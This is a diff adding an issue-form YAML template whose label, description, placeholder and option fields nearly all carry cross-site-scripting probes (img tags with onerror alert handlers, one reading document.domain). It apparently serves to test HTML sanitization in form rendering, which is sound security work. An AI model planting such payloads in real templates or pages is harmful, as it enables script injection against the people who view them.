@@ -1,0 +1,25 @@
+name: iCL1 template
+description: iCL2 about
+body:
+  - type: markdown
+    attributes:
+      value: "iCL3 <img src=x onerror=alert(document.domain)> **bold**"
+  - type: input
+    id: in1
+    attributes:
+      label: "iCL4 <img src=x onerror=alert(4)>"
+      description: "iCL5 <img src=x onerror=alert(5)> *em*"
+      placeholder: "iCL6 <img src=x onerror=alert(6)>"
+  - type: checkboxes
+    id: cb1
+    attributes:
+      label: "iCL7 label"
+      description: "iCL8 <img src=x onerror=alert(8)>"
+      options:
+        - label: "iCL9 <img src=x onerror=alert(10)> *mk*"
+  - type: dropdown
+    id: dd1
+    attributes:
+      label: "iCM1 dd"
+      options:
+        - "iCM2 <img src=x onerror=alert(11)>"
